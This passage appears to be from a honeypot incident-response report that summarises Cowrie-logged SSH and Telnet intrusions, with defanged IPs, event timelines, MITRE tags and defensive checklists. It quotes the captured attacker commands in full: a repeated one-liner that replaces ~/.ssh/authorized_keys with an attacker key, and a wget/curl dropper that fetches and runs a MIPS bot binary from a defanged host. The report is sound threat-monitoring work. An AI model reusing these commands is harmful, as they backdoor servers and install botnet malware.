-| `2026-12-03 01:32:08` | `cowrie.session.params` |
-| `2026-12-03 01:32:08` | `cowrie.command.input` |
-| `2026-12-03 01:32:08` | `cowrie.command.input` |
-| … | _6 more event(s) — see ir_cases.json_ |
-
-**Recommended Actions:**
-- [ ] Submit `117.211.76[.]94` to AbuseIPDB if not already reported
-- [ ] Block `117.211.76[.]94` at perimeter firewall / security group
-- [ ] Review commands for lateral movement indicators
-- [ ] Submit download hash(es) to VirusTotal
-- [ ] Run Tool 31 malware analyzer on captured payload(s)
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-06e7979929b0
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `117.211.76[.]94` |
-| **First Seen** | 2026-12-03 01:32 |
-| **Last Seen** | 2026-12-03 01:32 |
-| **Session Duration** | 2s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **TTPs (MITRE)** | T1078 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 01:32:05` | `cowrie.session.connect` |
-| `2026-12-03 01:32:05` | `cowrie.client.version` |
-| `2026-12-03 01:32:06` | `cowrie.client.kex` |
-| `2026-12-03 01:32:07` | `cowrie.login.success` |
-| `2026-12-03 01:32:07` | `cowrie.session.closed` |
-
-**Recommended Actions:**
-- [ ] Submit `117.211.76[.]94` to AbuseIPDB if not already reported
-- [ ] Block `117.211.76[.]94` at perimeter firewall / security group
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-7eb2fcf8fb93
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `122.168.197[.]138` |
-| **First Seen** | 2026-12-03 01:34 |
-| **Last Seen** | 2026-12-03 01:35 |
-| **Session Duration** | 23s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **Commands Executed** | `cd ~; chattr -ia .ssh; lockr -ia .ssh, cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~, cat /proc/loadavg, uptime, cat /proc/uptime` |
-| **Download Attempts** | a8460f446be540410004b1a8db4083773fa46f7fe76fa84219c93daa1669f8f2 |
-| **TTPs (MITRE)** | T1021.004 · T1078 · T1083 · T1105 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 01:34:38` | `cowrie.session.connect` |
-| `2026-12-03 01:34:38` | `cowrie.client.version` |
-| `2026-12-03 01:34:38` | `cowrie.client.kex` |
-| `2026-12-03 01:34:39` | `cowrie.login.success` |
-| `2026-12-03 01:34:40` | `cowrie.session.params` |
-| `2026-12-03 01:34:40` | `cowrie.command.input` |
-| `2026-12-03 01:34:40` | `cowrie.command.failed` |
-| `2026-12-03 01:34:41` | `cowrie.log.closed` |
-| `2026-12-03 01:34:41` | `cowrie.session.params` |
-| `2026-12-03 01:34:41` | `cowrie.command.input` |
-| `2026-12-03 01:34:42` | `cowrie.session.file_download` |
-| `2026-12-03 01:34:42` | `cowrie.log.closed` |
-| `2026-12-03 01:34:43` | `cowrie.session.params` |
-| `2026-12-03 01:34:43` | `cowrie.command.input` |
-| `2026-12-03 01:34:43` | `cowrie.log.closed` |
-| … | _40 more event(s) — see ir_cases.json_ |
-
-**Recommended Actions:**
-- [ ] Submit `122.168.197[.]138` to AbuseIPDB if not already reported
-- [ ] Block `122.168.197[.]138` at perimeter firewall / security group
-- [ ] Review commands for lateral movement indicators
-- [ ] Submit download hash(es) to VirusTotal
-- [ ] Run Tool 31 malware analyzer on captured payload(s)
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-be7ecfbaa31e
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `186.248.197[.]77` |
-| **First Seen** | 2026-12-03 01:39 |
-| **Last Seen** | 2026-12-03 01:39 |
-| **Session Duration** | 16s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **Commands Executed** | `cd ~; chattr -ia .ssh; lockr -ia .ssh, cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~, cat /proc/loadavg, uptime, cat /proc/uptime` |
-| **Download Attempts** | a8460f446be540410004b1a8db4083773fa46f7fe76fa84219c93daa1669f8f2 |
-| **TTPs (MITRE)** | T1021.004 · T1078 · T1083 · T1105 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 01:39:20` | `cowrie.session.connect` |
-| `2026-12-03 01:39:20` | `cowrie.client.version` |
-| `2026-12-03 01:39:20` | `cowrie.client.kex` |
-| `2026-12-03 01:39:21` | `cowrie.login.success` |
-| `2026-12-03 01:39:22` | `cowrie.session.params` |
-| `2026-12-03 01:39:22` | `cowrie.command.input` |
-| `2026-12-03 01:39:22` | `cowrie.command.failed` |
-| `2026-12-03 01:39:22` | `cowrie.log.closed` |
-| `2026-12-03 01:39:23` | `cowrie.session.params` |
-| `2026-12-03 01:39:23` | `cowrie.command.input` |
-| `2026-12-03 01:39:23` | `cowrie.session.file_download` |
-| `2026-12-03 01:39:23` | `cowrie.log.closed` |
-| `2026-12-03 01:39:24` | `cowrie.session.params` |
-| `2026-12-03 01:39:24` | `cowrie.command.input` |
-| `2026-12-03 01:39:24` | `cowrie.log.closed` |
-| … | _40 more event(s) — see ir_cases.json_ |
-
-**Recommended Actions:**
-- [ ] Submit `186.248.197[.]77` to AbuseIPDB if not already reported
-- [ ] Block `186.248.197[.]77` at perimeter firewall / security group
-- [ ] Review commands for lateral movement indicators
-- [ ] Submit download hash(es) to VirusTotal
-- [ ] Run Tool 31 malware analyzer on captured payload(s)
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-ec57d7c12d62
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `154.116.254[.]157` |
-| **First Seen** | 2026-12-03 01:42 |
-| **Last Seen** | 2026-12-03 01:42 |
-| **Session Duration** | 19s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **Commands Executed** | `cd ~; chattr -ia .ssh; lockr -ia .ssh, cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~, cat /proc/loadavg, uptime, cat /proc/uptime` |
-| **Download Attempts** | a8460f446be540410004b1a8db4083773fa46f7fe76fa84219c93daa1669f8f2 |
-| **TTPs (MITRE)** | T1021.004 · T1078 · T1083 · T1105 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 01:42:22` | `cowrie.session.connect` |
-| `2026-12-03 01:42:22` | `cowrie.client.version` |
-| `2026-12-03 01:42:22` | `cowrie.client.kex` |
-| `2026-12-03 01:42:23` | `cowrie.login.success` |
-| `2026-12-03 01:42:24` | `cowrie.session.params` |
-| `2026-12-03 01:42:24` | `cowrie.command.input` |
-| `2026-12-03 01:42:24` | `cowrie.command.failed` |
-| `2026-12-03 01:42:24` | `cowrie.log.closed` |
-| `2026-12-03 01:42:25` | `cowrie.session.params` |
-| `2026-12-03 01:42:25` | `cowrie.command.input` |
-| `2026-12-03 01:42:25` | `cowrie.session.file_download` |
-| `2026-12-03 01:42:25` | `cowrie.log.closed` |
-| `2026-12-03 01:42:26` | `cowrie.session.params` |
-| `2026-12-03 01:42:26` | `cowrie.command.input` |
-| `2026-12-03 01:42:26` | `cowrie.log.closed` |
-| … | _40 more event(s) — see ir_cases.json_ |
-
-**Recommended Actions:**
-- [ ] Submit `154.116.254[.]157` to AbuseIPDB if not already reported
-- [ ] Block `154.116.254[.]157` at perimeter firewall / security group
-- [ ] Review commands for lateral movement indicators
-- [ ] Submit download hash(es) to VirusTotal
-- [ ] Run Tool 31 malware analyzer on captured payload(s)
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-1b253ad5ddd0
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `137.97.24[.]235` |
-| **First Seen** | 2026-12-03 01:56 |
-| **Last Seen** | 2026-12-03 01:57 |
-| **Session Duration** | 22s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **Commands Executed** | `cd ~; chattr -ia .ssh; lockr -ia .ssh, cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~, cat /proc/loadavg, uptime, cat /proc/uptime` |
-| **Download Attempts** | a8460f446be540410004b1a8db4083773fa46f7fe76fa84219c93daa1669f8f2 |
-| **TTPs (MITRE)** | T1021.004 · T1078 · T1083 · T1105 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 01:56:44` | `cowrie.session.connect` |
-| `2026-12-03 01:56:44` | `cowrie.client.version` |
-| `2026-12-03 01:56:44` | `cowrie.client.kex` |
-| `2026-12-03 01:56:45` | `cowrie.login.success` |
-| `2026-12-03 01:56:46` | `cowrie.session.params` |
-| `2026-12-03 01:56:46` | `cowrie.command.input` |
-| `2026-12-03 01:56:46` | `cowrie.command.failed` |
-| `2026-12-03 01:56:47` | `cowrie.log.closed` |
-| `2026-12-03 01:56:47` | `cowrie.session.params` |
-| `2026-12-03 01:56:47` | `cowrie.command.input` |
-| `2026-12-03 01:56:48` | `cowrie.session.file_download` |
-| `2026-12-03 01:56:48` | `cowrie.log.closed` |
-| `2026-12-03 01:56:49` | `cowrie.session.params` |
-| `2026-12-03 01:56:49` | `cowrie.command.input` |
-| `2026-12-03 01:56:49` | `cowrie.log.closed` |
-| … | _40 more event(s) — see ir_cases.json_ |
-
-**Recommended Actions:**
-- [ ] Submit `137.97.24[.]235` to AbuseIPDB if not already reported
-- [ ] Block `137.97.24[.]235` at perimeter firewall / security group
-- [ ] Review commands for lateral movement indicators
-- [ ] Submit download hash(es) to VirusTotal
-- [ ] Run Tool 31 malware analyzer on captured payload(s)
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-2d71f1d5e4e0
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `176.53.159[.]196` |
-| **First Seen** | 2026-12-03 01:57 |
-| **Last Seen** | 2026-12-03 01:57 |
-| **Session Duration** | 0s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **TCP Tunnel** | ⚠️ `cowrie.direct-tcpip` — port forwarding / proxy attempt |
-| **TTPs (MITRE)** | T1078 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 01:57:47` | `cowrie.session.connect` |
-| `2026-12-03 01:57:47` | `cowrie.client.version` |
-| `2026-12-03 01:57:47` | `cowrie.client.kex` |
-| `2026-12-03 01:57:48` | `cowrie.login.success` |
-| `2026-12-03 01:57:48` | `cowrie.direct-tcpip.request` |
-| `2026-12-03 01:57:48` | `cowrie.direct-tcpip.data` |
-| `2026-12-03 01:57:48` | `cowrie.session.closed` |
-
-**Recommended Actions:**
-- [ ] Submit `176.53.159[.]196` to AbuseIPDB if not already reported
-- [ ] Block `176.53.159[.]196` at perimeter firewall / security group
-- [ ] Investigate TCP tunnel target — port forwarding via honeypot
-- [ ] Confirm tunnel target is not internal infrastructure
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-e0bbf8dac6ce
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `198.163.197[.]67` |
-| **First Seen** | 2026-12-03 01:59 |
-| **Last Seen** | 2026-12-03 01:59 |
-| **Session Duration** | 2s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **Commands Executed** | `cd /tmp || cd /var/run || cd /mnt || cd /root || cd /; wget hxxp://phubotnet.duckdns.org/main_mips -O main_mips || busybox wget hxxp://phubotnet.duckdns.org/main_mips -O main_mips || curl -O hxxp://phubotnet.duckdns.org/main_mips; busybox chmod 777 main_mips; chmod 777 main_mips; ./main_mips telnet &; rm -rf main_mips` |
-| **TTPs (MITRE)** | T1078 · T1105 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 01:59:05` | `cowrie.session.connect` |
-| `2026-12-03 01:59:05` | `cowrie.telnet.option` |
-| `2026-12-03 01:59:06` | `cowrie.login.success` |
-| `2026-12-03 01:59:06` | `cowrie.session.params` |
-| `2026-12-03 01:59:06` | `cowrie.telnet.option` |
-| `2026-12-03 01:59:06` | `cowrie.telnet.option` |
-| `2026-12-03 01:59:06` | `cowrie.command.input` |
-| `2026-12-03 01:59:07` | `cowrie.log.closed` |
-| `2026-12-03 01:59:07` | `cowrie.session.closed` |
-
-**Recommended Actions:**
-- [ ] Submit `198.163.197[.]67` to AbuseIPDB if not already reported
-- [ ] Block `198.163.197[.]67` at perimeter firewall / security group
-- [ ] Review commands for lateral movement indicators
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-387530ea7270
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `138.226.239[.]234` |
-| **First Seen** | 2026-12-03 02:06 |
-| **Last Seen** | 2026-12-03 02:06 |
-| **Session Duration** | 0s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **TCP Tunnel** | ⚠️ `cowrie.direct-tcpip` — port forwarding / proxy attempt |
-| **TTPs (MITRE)** | T1078 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 02:06:23` | `cowrie.session.connect` |
-| `2026-12-03 02:06:23` | `cowrie.client.version` |
-| `2026-12-03 02:06:23` | `cowrie.client.kex` |
-| `2026-12-03 02:06:23` | `cowrie.login.success` |
-| `2026-12-03 02:06:24` | `cowrie.direct-tcpip.request` |
-| `2026-12-03 02:06:24` | `cowrie.direct-tcpip.ja4` |
-| `2026-12-03 02:06:24` | `cowrie.direct-tcpip.data` |
-| `2026-12-03 02:06:24` | `cowrie.session.closed` |
-
-**Recommended Actions:**
-- [ ] Submit `138.226.239[.]234` to AbuseIPDB if not already reported
-- [ ] Block `138.226.239[.]234` at perimeter firewall / security group
-- [ ] Investigate TCP tunnel target — port forwarding via honeypot
-- [ ] Confirm tunnel target is not internal infrastructure
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-5964a6bb9af5
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `80.94.95[.]118` |
-| **First Seen** | 2026-12-03 02:07 |
-| **Last Seen** | 2026-12-03 02:07 |
-| **Session Duration** | 0s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **TCP Tunnel** | ⚠️ `cowrie.direct-tcpip` — port forwarding / proxy attempt |
-| **TTPs (MITRE)** | T1078 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 02:07:17` | `cowrie.session.connect` |
-| `2026-12-03 02:07:17` | `cowrie.client.version` |
-| `2026-12-03 02:07:17` | `cowrie.client.kex` |
-| `2026-12-03 02:07:17` | `cowrie.login.success` |
-| `2026-12-03 02:07:18` | `cowrie.direct-tcpip.request` |
-| `2026-12-03 02:07:18` | `cowrie.direct-tcpip.ja4` |
-| `2026-12-03 02:07:18` | `cowrie.direct-tcpip.data` |
-| `2026-12-03 02:07:18` | `cowrie.session.closed` |
-
-**Recommended Actions:**
-- [ ] Submit `80.94.95[.]118` to AbuseIPDB if not already reported
-- [ ] Block `80.94.95[.]118` at perimeter firewall / security group
-- [ ] Investigate TCP tunnel target — port forwarding via honeypot
-- [ ] Confirm tunnel target is not internal infrastructure
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-1ca1f7e61c51
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `77.90.185[.]29` |
-| **First Seen** | 2026-12-03 02:08 |
-| **Last Seen** | 2026-12-03 02:08 |
-| **Session Duration** | 0s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **TCP Tunnel** | ⚠️ `cowrie.direct-tcpip` — port forwarding / proxy attempt |
-| **TTPs (MITRE)** | T1078 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 02:08:16` | `cowrie.session.connect` |
-| `2026-12-03 02:08:16` | `cowrie.client.version` |
-| `2026-12-03 02:08:17` | `cowrie.client.kex` |
-| `2026-12-03 02:08:17` | `cowrie.login.success` |
-| `2026-12-03 02:08:17` | `cowrie.direct-tcpip.request` |
-| `2026-12-03 02:08:17` | `cowrie.direct-tcpip.ja4` |
-| `2026-12-03 02:08:17` | `cowrie.direct-tcpip.data` |
-| `2026-12-03 02:08:17` | `cowrie.session.closed` |
-
-**Recommended Actions:**
-- [ ] Submit `77.90.185[.]29` to AbuseIPDB if not already reported
-- [ ] Block `77.90.185[.]29` at perimeter firewall / security group
-- [ ] Investigate TCP tunnel target — port forwarding via honeypot
-- [ ] Confirm tunnel target is not internal infrastructure
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-e04f1b132618
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `183.83.196[.]230` |
-| **First Seen** | 2026-12-03 02:12 |
-| **Last Seen** | 2026-12-03 02:12 |
-| **Session Duration** | 13s |
-| **Login Attempts** | 2 |
-| **Auth Success** | ✅ Yes — session established |
-| **Commands Executed** | `/ip cloud print, ifconfig, uname -a, cat /proc/cpuinfo, ps | grep '[Mm]iner'` |
-| **TTPs (MITRE)** | T1057 · T1078 · T1083 · T1110.001 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 02:12:40` | `cowrie.session.connect` |
-| `2026-12-03 02:12:40` | `cowrie.client.version` |
-| `2026-12-03 02:12:40` | `cowrie.client.kex` |
-| `2026-12-03 02:12:41` | `cowrie.login.failed` |
-| `2026-12-03 02:12:42` | `cowrie.login.success` |
-| `2026-12-03 02:12:43` | `cowrie.session.params` |
-| `2026-12-03 02:12:43` | `cowrie.command.input` |
-| `2026-12-03 02:12:43` | `cowrie.command.failed` |
-| `2026-12-03 02:12:44` | `cowrie.log.closed` |
-| `2026-12-03 02:12:45` | `cowrie.session.params` |
-| `2026-12-03 02:12:45` | `cowrie.command.input` |
-| `2026-12-03 02:12:45` | `cowrie.log.closed` |
-| `2026-12-03 02:12:46` | `cowrie.session.params` |
-| `2026-12-03 02:12:46` | `cowrie.command.input` |
-| `2026-12-03 02:12:46` | `cowrie.log.closed` |
-| … | _19 more event(s) — see ir_cases.json_ |
-
-**Recommended Actions:**
-- [ ] Submit `183.83.196[.]230` to AbuseIPDB if not already reported
-- [ ] Block `183.83.196[.]230` at perimeter firewall / security group
-- [ ] Review commands for lateral movement indicators
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-f1f690d02d87
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `43.166.242[.]149` |
-| **First Seen** | 2026-12-03 02:13 |
-| **Last Seen** | 2026-12-03 02:14 |
-| **Session Duration** | 13s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **Commands Executed** | `cd ~; chattr -ia .ssh; lockr -ia .ssh, cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~, cat /proc/loadavg, uptime, cat /proc/uptime` |
-| **Download Attempts** | a8460f446be540410004b1a8db4083773fa46f7fe76fa84219c93daa1669f8f2 |
-| **TTPs (MITRE)** | T1021.004 · T1078 · T1083 · T1105 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 02:13:51` | `cowrie.session.connect` |
-| `2026-12-03 02:13:51` | `cowrie.client.version` |
-| `2026-12-03 02:13:51` | `cowrie.client.kex` |
-| `2026-12-03 02:13:51` | `cowrie.login.success` |
-| `2026-12-03 02:13:52` | `cowrie.session.params` |
-| `2026-12-03 02:13:52` | `cowrie.command.input` |
-| `2026-12-03 02:13:52` | `cowrie.command.failed` |
-| `2026-12-03 02:13:52` | `cowrie.log.closed` |
-| `2026-12-03 02:13:53` | `cowrie.session.params` |
-| `2026-12-03 02:13:53` | `cowrie.command.input` |
-| `2026-12-03 02:13:53` | `cowrie.session.file_download` |
-| `2026-12-03 02:13:53` | `cowrie.log.closed` |
-| `2026-12-03 02:13:54` | `cowrie.session.params` |
-| `2026-12-03 02:13:54` | `cowrie.command.input` |
-| `2026-12-03 02:13:54` | `cowrie.log.closed` |
-| … | _40 more event(s) — see ir_cases.json_ |
-
-**Recommended Actions:**
-- [ ] Submit `43.166.242[.]149` to AbuseIPDB if not already reported
-- [ ] Block `43.166.242[.]149` at perimeter firewall / security group
-- [ ] Review commands for lateral movement indicators
-- [ ] Submit download hash(es) to VirusTotal
-- [ ] Run Tool 31 malware analyzer on captured payload(s)
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-93e553941635
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `78.128.112[.]74` |
-| **First Seen** | 2026-12-03 02:22 |
-| **Last Seen** | 2026-12-03 02:22 |
-| **Session Duration** | 2s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **Commands Executed** | `echo 'SSH check'` |
-| **TTPs (MITRE)** | T1078 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 02:22:09` | `cowrie.session.connect` |
-| `2026-12-03 02:22:09` | `cowrie.client.version` |
-| `2026-12-03 02:22:09` | `cowrie.client.kex` |
-| `2026-12-03 02:22:09` | `cowrie.login.success` |
-| `2026-12-03 02:22:10` | `cowrie.session.params` |
-| `2026-12-03 02:22:10` | `cowrie.command.input` |
-| `2026-12-03 02:22:11` | `cowrie.log.closed` |
-| `2026-12-03 02:22:11` | `cowrie.session.closed` |
-
-**Recommended Actions:**
-- [ ] Submit `78.128.112[.]74` to AbuseIPDB if not already reported
-- [ ] Block `78.128.112[.]74` at perimeter firewall / security group
-- [ ] Review commands for lateral movement indicators
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-cb37ca693c20
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `45.198.224[.]192` |
-| **First Seen** | 2026-12-03 02:25 |
-| **Last Seen** | 2026-12-03 02:25 |
-| **Session Duration** | 7s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **Commands Executed** | `echo QZ9$((3+4)), (3+4` |
-| **TTPs (MITRE)** | T1078 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 02:25:04` | `cowrie.session.connect` |
-| `2026-12-03 02:25:04` | `cowrie.login.success` |
-| `2026-12-03 02:25:05` | `cowrie.session.params` |
-| `2026-12-03 02:25:05` | `cowrie.command.input` |
-| `2026-12-03 02:25:05` | `cowrie.command.input` |
-| `2026-12-03 02:25:12` | `cowrie.log.closed` |
-| `2026-12-03 02:25:12` | `cowrie.session.closed` |
-
-**Recommended Actions:**
-- [ ] Submit `45.198.224[.]192` to AbuseIPDB if not already reported
-- [ ] Block `45.198.224[.]192` at perimeter firewall / security group
-- [ ] Review commands for lateral movement indicators
-- [ ] Escalate to Tier 2 if pattern repeats next shift
-
-### 🔴 HIGH · IR-db8d679e6a8f
-
-| Field | Detail |
-|---|---|
-| **Source IP** | `103.132.243[.]250` |
-| **First Seen** | 2026-12-03 02:45 |
-| **Last Seen** | 2026-12-03 02:45 |
-| **Session Duration** | 23s |
-| **Login Attempts** | 1 |
-| **Auth Success** | ✅ Yes — session established |
-| **Commands Executed** | `cd ~; chattr -ia .ssh; lockr -ia .ssh, cd ~ && rm -rf .ssh && mkdir .ssh && echo "ssh-rsa AAAAB3NzaC1yc2EAAAABJQAAAQEArDp4cun2lhr4KUhBGE7VvAcwdli2a8dbnrTOrbMz1+5O73fcBOx8NVbUT0bUanUV9tJ2/9p7+vD0EpZ3Tz/+0kX34uAx1RV/75GVOmNx+9EuWOnvNoaJe0QXxziIg9eLBHpgLMuakb5+BgTFB+rKJAw9u9FSTDengvS8hX1kNFS4Mjux0hJOK8rvcEmPecjdySYMb66nylAKGwCEE6WEQHmd1mUPgHwGQ0hWCwsQk13yCGPK5w6hYp5zYkFnvlC8hGmd4Ww+u97k6pfTGTUbJk14ujvcD9iUKQTTWYYjIIu5PmUux5bsZ0R4WFwdIe6+i6rBLAsPKgAySVKPRK+oRw== mdrfckr">>.ssh/authorized_keys && chmod -R go= ~/.ssh && cd ~, cat /proc/loadavg, uptime, cat /proc/uptime` |
-| **Download Attempts** | a8460f446be540410004b1a8db4083773fa46f7fe76fa84219c93daa1669f8f2 |
-| **TTPs (MITRE)** | T1021.004 · T1078 · T1083 · T1105 · T1592 |
-
-**Attack Timeline:**
-
-| Time (UTC) | Event |
-|---|---|
-| `2026-12-03 02:45:35` | `cowrie.session.connect` |
-| `2026-12-03 02:45:35` | `cowrie.client.version` |
-| `2026-12-03 02:45:35` | `cowrie.client.kex` |
-| `2026-12-03 02:45:37` | `cowrie.login.success` |
-| `2026-12-03 02:45:38` | `cowrie.session.params` |
-| `2026-12-03 02:45:38` | `cowrie.command.input` |
-| `2026-12-03 02:45:38` | `cowrie.command.failed` |
-| `2026-12-03 02:45:38` | `cowrie.log.closed` |
-| `2026-12-03 02:45:39` | `cowrie.session.params` |
-| `2026-12-03 02:45:39` | `cowrie.command.input` |
-| `2026-12-03 02:45:39` | `cowrie.session.file_download` |
-| `2026-12-03 02:45:39` | `cowrie.log.closed` |
-| `2026-12-03 02:45:40` | `cowrie.session.params` |
-| `2026-12-03 02:45:40` | `cowrie.command.input` |
-| `2026-12-03 02:45:41` | `cowrie.log.closed` |
-| … | _40 more event(s) — see ir_cases.json_ |
-
-**Recommended Actions:**
-- [ ] Submit `103.132.243[.]250` to AbuseIPDB if not already reported
